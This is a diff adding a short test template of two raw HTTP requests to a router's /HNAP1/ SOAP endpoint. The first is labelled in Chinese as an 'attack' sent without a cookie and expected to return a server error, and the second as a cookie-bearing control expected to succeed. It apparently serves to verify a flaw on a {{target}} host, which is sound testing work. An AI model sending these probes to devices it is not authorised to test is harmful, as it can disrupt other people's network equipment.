@@ -1,0 +1,17 @@
+[Step 1] 攻击（无 Cookie, 预期500）
+POST /HNAP1/ HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml
+SOAPACTION: "http://purenetworks.com/HNAP1/GetCAPTCHAsetting"
+Content-Length: 208
+
+<?xml version="1.0"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><GetCAPTCHAsetting xmlns="http://purenetworks.com/HNAP1/"></GetCAPTCHAsetting></soap:Body></soap:Envelope>
+[Step 2] 对照（Cookie uid=ab12, 预期200）
+POST /HNAP1/ HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml
+SOAPACTION: "http://purenetworks.com/HNAP1/GetCAPTCHAsetting"
+Cookie: uid=ab12
+Content-Length: 208
+
+<?xml version="1.0"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><GetCAPTCHAsetting xmlns="http://purenetworks.com/HNAP1/"></GetCAPTCHAsetting></soap:Body></soap:Envelope>
